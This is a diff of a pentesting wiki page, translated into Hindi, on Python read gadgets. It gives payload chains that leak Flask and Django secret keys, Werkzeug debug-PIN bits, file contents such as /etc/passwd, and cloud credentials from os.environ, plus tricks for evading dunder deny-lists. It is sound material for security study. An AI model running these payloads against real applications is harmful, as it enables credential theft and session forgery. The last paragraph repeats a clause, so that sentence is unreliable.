@@ -1,43 +1,50 @@
-# Python Internal Read Gadgets
+# <span class="translation-source-anchor" id="python-internal-read-gadgets"></span>Python के आंतरिक डेटा को पढ़ने वाले गैजेट
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## <span class="translation-source-anchor" id="basic-information"></span>बुनियादी जानकारी
+## <span class="translation-source-anchor" id="basic-information"></span>मूल जानकारी
 
-[**Python Format Strings**](bypass-python-sandboxes/index.html#python-format-string) या [**Class Pollution**](class-pollution-pythons-prototype-pollution.md) जैसी विभिन्न vulnerabilities आपको **Python के internal data को read करने की अनुमति दे सकती हैं, लेकिन code execute करने की नहीं**। इसलिए, एक pentester को इन read permissions का अधिकतम उपयोग करके **sensitive privileges प्राप्त करने और vulnerability को escalate करने** की आवश्यकता होगी।
+[**Python फ़ॉर्मैट स्ट्रिंग**](bypass-python-sandboxes/index.html#python-format-string) या [**क्लास प्रदूषण**](class-pollution-pythons-prototype-pollution.md) जैसी अलग-अलग कमज़ोरियाँ आपको **Python का आंतरिक डेटा पढ़ने की अनुमति दे सकती हैं, लेकिन कोड निष्पादित करने की नहीं**। इसलिए, पेंटेस्टर को इन पढ़ने की अनुमतियों का अधिकतम उपयोग करके **संवेदनशील विशेषाधिकार प्राप्त करने और कमज़ोरी को और गंभीर बनाने** की ज़रूरत होगी।
 
-### Flask - secret key read करना
+### <span class="translation-source-anchor" id="flask---read-secret-key"></span>Flask - गुप्त कुंजी पढ़ना
 
-Flask application के मुख्य page पर संभवतः **`app`** global object मौजूद होगा, जहाँ यह **secret configured** होता है।
+Flask एप्लिकेशन के मुख्य पेज पर संभवतः **`app`** ग्लोबल ऑब्जेक्ट होगा, जहाँ यह **गुप्त कुंजी कॉन्फ़िगर की जाती है**।
+
 ```python
 app = Flask(__name__, template_folder='templates')
 app.secret_key = '(:secret:)'
 ```
-इस case में [**Bypass Python sandboxes page**](bypass-python-sandboxes/index.html) के किसी भी gadget का उपयोग करके **access global objects** करना और इस object तक पहुँचना संभव है।
 
-यदि **the vulnerability is in a different python file**, तो files को traverse करने के लिए एक gadget की आवश्यकता होगी, ताकि main file तक पहुँचकर **access the global object `app.secret_key`** किया जा सके और इस key को जानकर [**escalate privileges**](../../network-services-pentesting/pentesting-web/flask.md#flask-unsign) किया जा सके।
+इस मामले में, [**Python सैंडबॉक्स को बायपास करने वाला पेज**](bypass-python-sandboxes/index.html) से **ग्लोबल ऑब्जेक्ट तक पहुँचने** वाले किसी भी गैजेट का इस्तेमाल करके इस ऑब्जेक्ट तक पहुँचना संभव है।
 
-इस [writeup](https://ctftime.org/writeup/36082) से लिया गया payload:<sup>[[3]](#references)</sup>
+ऐसी स्थिति में, जहाँ **कमज़ोरी किसी दूसरी Python फ़ाइल में हो**, मुख्य फ़ाइल तक पहुँचने के लिए फ़ाइलों में आगे बढ़ने वाला गैजेट चाहिए, ताकि **ग्लोबल ऑब्जेक्ट `app.secret_key` तक पहुँचा** जा सके और इस कुंजी को जानकर [**विशेषाधिकार बढ़ाए** ](../../network-services-pentesting/pentesting-web/flask.md#flask-unsign) जा सकें।
+
+इस [राइटअप से](https://ctftime.org/writeup/36082) इस तरह का पेलोड:<sup>[[3]](#references)</sup>
+
 ```python
 __init__.__globals__.__loader__.__init__.__globals__.sys.modules.__main__.app.secret_key
 ```
-इस payload का उपयोग **`app.secret_key` पढ़ने** के लिए करें। यदि original bug आपको write primitive भी देता है (उदाहरण के लिए, class pollution), तो इसी path का उपयोग इसे बदलने और अधिक privileged Flask cookies को sign करने के लिए किया जा सकता है।
 
-### Werkzeug - machine_id और node uuid
+**`app.secret_key` पढ़ने** के लिए इस पेलोड का इस्तेमाल करें। अगर मूल बग से आपको लिखने की क्षमता भी मिलती है (उदाहरण के लिए, क्लास प्रदूषण), तो इसी पथ का इस्तेमाल करके इसे बदला जा सकता है और अधिक विशेषाधिकार वाले Flask कुकीज़ पर हस्ताक्षर किए जा सकते हैं।
 
-[**इस writeup के payload का उपयोग करके**](https://vozec.fr/writeups/tweedle-dum-dee/) आप **machine_id** और **uuid** node तक access प्राप्त कर सकेंगे, जो वे **private bits** हैं जिनकी आवश्यकता [**Werkzeug pin generate करने**](../../network-services-pentesting/pentesting-web/werkzeug.md) और `/console` में Python console तक access प्राप्त करने के लिए होती है, यदि **debug mode enabled** हो:<sup>[[4]](#references)</sup>
+### <span class="translation-source-anchor" id="werkzeug---machine_id-and-node-uuid"></span>Werkzeug - machine_id और node uuid
+
+[**इस राइटअप के इन पेलोड का इस्तेमाल करके**](https://vozec.fr/writeups/tweedle-dum-dee/), आप **machine_id** और **uuid** नोड तक पहुँच पाएँगे, जो **निजी बिट्स** हैं और [**Werkzeug पिन बनाने**](../../network-services-pentesting/pentesting-web/werkzeug.md) तथा `/console` में Python कंसोल तक पहुँचने के लिए आवश्यक हैं, बशर्ते **डिबग मोड सक्षम हो**:<sup>[[4]](#references)</sup>
+
 ```python
 {ua.__class__.__init__.__globals__[t].sys.modules[werkzeug.debug]._machine_id}
 {ua.__class__.__init__.__globals__[t].sys.modules[werkzeug.debug].uuid._node}
 ```
+
 > [!WARNING]
-> ध्यान दें कि वेब पेज में कुछ **error** उत्पन्न करके आप **servers local path to the `app.py`** प्राप्त कर सकते हैं, जो आपको **path** देगा।
+> ध्यान दें कि वेब पेज पर कुछ **त्रुटि** उत्पन्न करके आप **`app.py` का सर्वर पर मौजूद स्थानीय पथ** प्राप्त कर सकते हैं, जिससे आपको **पथ मिल जाएगा**।
 
-यदि vulnerability किसी अलग python file में है, तो main python file से objects को access करने के लिए पिछली Flask trick देखें।
+अगर कमज़ोरी किसी दूसरी Python फ़ाइल में है, तो मुख्य Python फ़ाइल के ऑब्जेक्ट तक पहुँचने के लिए Flask की पिछली तरकीब देखें।
 
-### Django - SECRET_KEY और settings module
+### <span class="translation-source-anchor" id="django---secret_key-and-settings-module"></span>Django - SECRET_KEY और सेटिंग्स मॉड्यूल
 
-Application शुरू होने के बाद Django settings object को `sys.modules` में cache किया जाता है। केवल read primitives के साथ आप **SECRET_KEY**, fallback keys, database credentials या signing salts को leak कर सकते हैं:
+एप्लिकेशन शुरू होने के बाद Django सेटिंग्स ऑब्जेक्ट `sys.modules` में कैश हो जाता है। केवल पढ़ने की क्षमता से आप **`SECRET_KEY`**, फ़ॉलबैक कुंजियाँ, डेटाबेस क्रेडेंशियल या हस्ताक्षर करने वाले सॉल्ट उजागर कर सकते हैं:
+
 ```python
 # When DJANGO_SETTINGS_MODULE is set (usual case)
 sys.modules[os.environ['DJANGO_SETTINGS_MODULE']].SECRET_KEY
@@ -45,66 +52,79 @@ sys.modules[os.environ['DJANGO_SETTINGS_MODULE']].SECRET_KEY
 # Through the global settings proxy
 a = sys.modules['django.conf'].settings
 (a.SECRET_KEY, a.SECRET_KEY_FALLBACKS, a.DATABASES, a.SIGNING_BACKEND,
-a.SESSION_ENGINE, a.SESSION_SERIALIZER)
+ a.SESSION_ENGINE, a.SESSION_SERIALIZER)
 ```
-यदि vulnerable gadget किसी अन्य module में है, तो पहले globals में खोजें:
+
+अगर कमज़ोर गैजेट किसी दूसरे मॉड्यूल में है, तो पहले ग्लोबल्स में आगे बढ़ें:
+
 ```python
 __init__.__globals__['sys'].modules['django.conf'].settings.SECRET_KEY
 ```
-`SECRET_KEY_FALLBACKS` वर्तमान `SECRET_KEY` जितने ही मूल्यवान हैं: rotation के दौरान वे अभी भी पुराने signed values को validate करते हैं।<sup>[[1]](#references)</sup> साथ ही `SESSION_ENGINE` और `SESSION_SERIALIZER` भी leak करें, ताकि जल्दी निर्धारित किया जा सके कि impact केवल cookie forgery तक सीमित है या इससे अधिक गंभीर है। Web impact के विवरण के लिए [**Django pentesting page**](../../network-services-pentesting/pentesting-web/django.md) देखें।
 
-### Module loader gadgets - source code और files पढ़ना
+`SECRET_KEY_FALLBACKS` भी मौजूदा `SECRET_KEY` जितने ही मूल्यवान हैं: वे कुंजी बदलने की प्रक्रिया के दौरान पुराने हस्ताक्षरित मानों को अब भी मान्य ठहराते हैं।<sup>[[1]](#references)</sup> साथ ही, `SESSION_ENGINE` और `SESSION_SERIALIZER` भी उजागर करें, ताकि तुरंत पता चल सके कि प्रभाव केवल कुकी जालसाज़ी तक सीमित है या इससे भी गंभीर है। वेब पर प्रभाव के विवरण के लिए [**Django पेंटेस्टिंग पेज**](../../network-services-pentesting/pentesting-web/django.md) देखें।
 
-Loaded Python modules आमतौर पर एक `__loader__` रखते हैं। File-backed loaders अक्सर `get_source()` और `get_data()` expose करते हैं, जो **read-only primitives** के लिए बिल्कुल उपयुक्त हैं, जब आप पहले से किसी module object तक पहुंच सकते हैं लेकिन `open()` तक नहीं:
+### <span class="translation-source-anchor" id="module-loader-gadgets---read-source-code-and-files"></span>मॉड्यूल लोडर गैजेट - सोर्स कोड और फ़ाइलें पढ़ना
+
+लोड किए गए Python मॉड्यूल में आम तौर पर `__loader__` होता है। फ़ाइल-आधारित लोडर अक्सर `get_source()` और `get_data()` उपलब्ध कराते हैं, जो तब **केवल पढ़ने की क्षमता** देने वाले बेहतरीन तरीके हैं जब आप किसी मॉड्यूल ऑब्जेक्ट तक पहुँच सकते हों, लेकिन `open()` तक नहीं:
+
 ```python
 m = __init__.__globals__['sys'].modules['__main__']
 m.__loader__.get_source(m.__name__)   # source of app.py / __main__
 m.__loader__.get_data(m.__file__)     # raw bytes of the same file
 ```
-यह **config modules, blueprints, helper files or hidden routes** को dump करने और API keys, DSNs, flag paths या additional gadget entry points recover करने के लिए बहुत उपयोगी है।
 
-यदि आपके पास केवल subclass enumeration है, तो index को hard-code करने के बजाय loader में name से search करें:
+यह **कॉन्फ़िगरेशन मॉड्यूल, ब्लूप्रिंट, हेल्पर फ़ाइलें या छिपे हुए रूट** डंप करने और API कुंजियाँ, DSN, फ़्लैग पाथ या अतिरिक्त गैजेट एंट्री पॉइंट हासिल करने के लिए बहुत उपयोगी है।
+
+अगर आपके पास केवल सबक्लास एन्यूमरेशन है, तो इंडेक्स को हार्ड-कोड करने के बजाय नाम से लोडर खोजें:
+
 ```python
 # unbound call: first argument acts as a dummy self
 [c for c in object.__subclasses__() if c.__name__ == 'FileLoader'][0].get_data('.', '/etc/passwd')
 ```
-### Generator / coroutine frame globals
 
-यदि आप किसी generator/coroutine object को create या access कर सकते हैं, तो उसका frame किसी भी function `__globals__` gadget की आवश्यकता के बिना globals को leak कर सकता है। यह उन filters के विरुद्ध उपयोगी है जो केवल dunder names को block करते हैं और `gi_frame`, `ag_frame`, `cr_frame` या `f_globals` जैसे frame attributes को भूल जाते हैं:
+### <span class="translation-source-anchor" id="generator--coroutine-frame-globals"></span>जनरेटर / कॉरूटीन फ़्रेम के ग्लोबल्स
+
+अगर आप जनरेटर/कॉरूटीन ऑब्जेक्ट बना सकते हैं या उस तक पहुँच सकते हैं, तो उसका फ़्रेम किसी फ़ंक्शन `__globals__` गैजेट की ज़रूरत के **बिना ग्लोबल्स लीक कर सकता है**। यह उन फ़िल्टरों के विरुद्ध उपयोगी है जो केवल डंडर नामों को रोकते हैं और `gi_frame`, `ag_frame`, `cr_frame` या `f_globals` जैसी फ़्रेम विशेषताओं को भूल जाते हैं:
+
 ```python
 (_ for _ in ()).gi_frame.f_globals['__builtins__']
 (_ for _ in ()).gi_frame.f_globals['sys'].modules['os'].environ
 ```
-एक बार आपके पास frame globals आ जाएं, तो अन्य gadgets (`sys.modules`, settings objects, `os.environ`, आदि) की तरह बिल्कुल उसी तरीके से आगे बढ़ें। हाल के sandbox escapes में इसे बार-बार फिर से खोजा जा रहा है, क्योंकि `gi_frame` और `f_globals` dunder attributes नहीं हैं और अक्सर naive deny-lists से बच जाते हैं।
 
-### Loaded modules के माध्यम से Environment variables / cloud creds
+फ़्रेम ग्लोबल्स मिलने के बाद, अन्य गैजेट्स की तरह ही आगे बढ़ें (`sys.modules`, सेटिंग्स ऑब्जेक्ट, `os.environ` आदि)। हाल के सैंडबॉक्स एस्केप में यह तरीका बार-बार फिर से खोजा गया है, क्योंकि `gi_frame` और `f_globals` डंडर विशेषताएँ नहीं हैं और अक्सर भोली डिनाय-लिस्ट से बच निकलती हैं।
 
-कई jails अब भी कहीं न कहीं `os` या `sys` import करते हैं। आप किसी भी reachable function `__init__.__globals__` का abuse करके पहले से imported `os` module तक pivot कर सकते हैं और **environment variables** dump कर सकते हैं, जिनमें API tokens, cloud keys या flags हो सकते हैं:
+### <span class="translation-source-anchor" id="environment-variables--cloud-creds-via-loaded-modules"></span>लोड किए गए मॉड्यूल के ज़रिए पर्यावरण चर / क्लाउड क्रेडेंशियल
+
+कई जेल अब भी कहीं न कहीं `os` या `sys` इम्पोर्ट करती हैं। पहले से इम्पोर्ट किए गए `os` मॉड्यूल तक पहुँचने और API टोकन, क्लाउड कुंजियाँ या फ़्लैग वाले **पर्यावरण चर** डंप करने के लिए, किसी भी पहुँच योग्य फ़ंक्शन के `__init__.__globals__` का दुरुपयोग किया जा सकता है:
+
 ```python
 # Classic os._wrap_close subclass index may change per version
 cls = [c for c in object.__subclasses__() if 'os._wrap_close' in str(c)][0]
 cls.__init__.__globals__['os'].environ['AWS_SECRET_ACCESS_KEY']
 ```
-यदि subclass index को filter किया गया है, तो loaders का उपयोग करें:
+
+अगर सबक्लास इंडेक्स फ़िल्टर किया गया है, तो लोडर इस्तेमाल करें:
+
 ```python
 __loader__.__init__.__globals__['sys'].modules['os'].environ['FLAG']
 ```
-Environment variables अक्सर read से full compromise तक पहुँचने के लिए आवश्यक एकमात्र secrets होते हैं (cloud IAM keys, database URLs, signing keys आदि)।
 
-### Django-Unicorn class pollution (CVE-2025-24370)
+अक्सर पर्यावरण चर ही वे एकमात्र सीक्रेट होते हैं जिनकी रीड एक्सेस से पूर्ण समझौते तक पहुँचने के लिए ज़रूरत पड़ती है (क्लाउड IAM कुंजियाँ, डेटाबेस URL, साइनिंग कुंजियाँ आदि)।
 
-`django-unicorn` ([**GHSA-g9wf-5777-gq43**](https://github.com/adamghill/django-unicorn/security/advisories/GHSA-g9wf-5777-gq43), प्रभावित versions `<0.61.0`) crafted component requests के माध्यम से **class pollution** की अनुमति देता था। `__init__.__globals__` जैसा property path component-module globals और imported modules तक पहुँच सकता था; advisory में Django की `SECRET_KEY` और `os.environ` में values को overwrite करना दिखाया गया है, न कि केवल read-only exploit।<sup>[[5]](#references)</sup> यदि कोई अलग bug उसी object graph तक read access प्रदान करता है, तो code execution की आवश्यकता के बिना वे globals configuration और credentials उजागर कर सकते हैं।
+### <span class="translation-source-anchor" id="django-unicorn-class-pollution-cve-2025-24370"></span>Django-Unicorn क्लास पॉल्यूशन (CVE-2025-24370)
 
-### Gadget collections for chaining
+`django-unicorn` ([**GHSA-g9wf-5777-gq43**](https://github.com/adamghill/django-unicorn/security/advisories/GHSA-g9wf-5777-gq43), प्रभावित संस्करण `<0.61.0`) में तैयार किए गए कंपोनेंट अनुरोधों के ज़रिए **क्लास पॉल्यूशन** संभव था। `__init__.__globals__` जैसा प्रॉपर्टी पाथ कंपोनेंट-मॉड्यूल के ग्लोबल्स और इम्पोर्ट किए गए मॉड्यूल तक पहुँच सकता था; एडवाइज़री में Django की `SECRET_KEY` और `os.environ` के मानों को ओवरराइट करने का उदाहरण दिया गया है, सिर्फ़ रीड-ओनली एक्सप्लॉइट के बजाय।<sup>[[5]](#references)</sup> यदि कोई अलग बग उसी ऑब्जेक्ट ग्राफ़ तक रीड एक्सेस देता है, तो वे ग्लोबल्स कोड निष्पादन की आवश्यकता के बिना कॉन्फ़िगरेशन और क्रेडेंशियल उजागर कर सकते हैं।
 
-Recent CTFs और pyjail research attribute access और subclass enumeration का उपयोग करके बनाए गए reliable read chains दिखाते हैं। [**pyjailbreaker**](https://github.com/jailctf/pyjailbreaker) जैसी community-maintained lists सैकड़ों minimal gadgets को catalog करती हैं, जिन्हें objects से `__globals__`, `sys.modules` और अंततः sensitive data तक traverse करने के लिए combine किया जा सकता है।<sup>[[2]](#references)</sup> Raw subclass indexes के बजाय **attribute/name based searches** को प्राथमिकता दें, क्योंकि `os._wrap_close`, `FileLoader`, `warnings.catch_warnings` आदि की position Python versions और अतिरिक्त imported libraries के साथ बदलती रहती है।
+### <span class="translation-source-anchor" id="gadget-collections-for-chaining"></span>चेनिंग के लिए गैजेट संग्रह
+
+हाल के CTF और pyjail शोध से पता चलता है कि केवल एट्रिब्यूट एक्सेस और सबक्लास एन्यूमरेशन का इस्तेमाल करके विश्वसनीय रीड चेन बनाई जा सकती हैं। [**pyjailbreaker**](https://github.com/jailctf/pyjailbreaker) जैसी समुदाय-संचालित सूचियों में सैकड़ों छोटे गैजेट दर्ज हैं, जिन्हें जोड़कर ऑब्जेक्ट्स से `__globals__` तक पहुँचा जा सकता है, `sys.modules` और अंततः संवेदनशील डेटा तक।<sup>[[2]](#references)</sup> कच्चे सबक्लास इंडेक्स के बजाय **एट्रिब्यूट/नाम-आधारित खोजों** को प्राथमिकता दें, क्योंकि Python संस्करणों और अतिरिक्त इम्पोर्ट की गई लाइब्रेरी के अनुसार `os._wrap_close`, `FileLoader`, `warnings.catch_warnings` आदि की स्थिति बदल जाती है। आदि की स्थिति Python संस्करणों और अतिरिक्त इम्पोर्ट की गई लाइब्रेरी के अनुसार बदल जाती है।
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Django cryptographic signing docs](https://docs.djangoproject.com/en/6.0/topics/signing/)
-- [2] [pyjailbreaker – Python sandbox gadget wiki](https://github.com/jailctf/pyjailbreaker)
-- [3] [CTFtime.org / idekCTF 2022 / task manager / Writeup](https://ctftime.org/writeup/36082)
-- [4] [Tweedle Dum & Dee – FCSC 2023 writeup](https://vozec.fr/writeups/tweedle-dum-dee/)
-- [5] [Django-Unicorn Class Pollution Vulnerability, Leading to RCE, XSS, DoS and Authentication Bypass (GHSA-g9wf-5777-gq43)](https://github.com/adamghill/django-unicorn/security/advisories/GHSA-g9wf-5777-gq43)
+- [1] [Django क्रिप्टोग्राफ़िक साइनिंग दस्तावेज़](https://docs.djangoproject.com/en/6.0/topics/signing/)
+- [2] [pyjailbreaker – Python सैंडबॉक्स गैजेट विकी](https://github.com/jailctf/pyjailbreaker)
+- [3] [CTFtime.org / idekCTF 2022 / task manager / राइटअप](https://ctftime.org/writeup/36082)
+- [4] [Tweedle Dum & Dee – FCSC 2023 राइटअप](https://vozec.fr/writeups/tweedle-dum-dee/)
+- [5] [Django-Unicorn क्लास पॉल्यूशन की कमज़ोरी, जिससे RCE, XSS, DoS और प्रमाणीकरण बायपास संभव है (GHSA-g9wf-5777-gq43)](https://github.com/adamghill/django-unicorn/security/advisories/GHSA-g9wf-5777-gq43)
 
 {{#include ../../banners/hacktricks-training.md}}
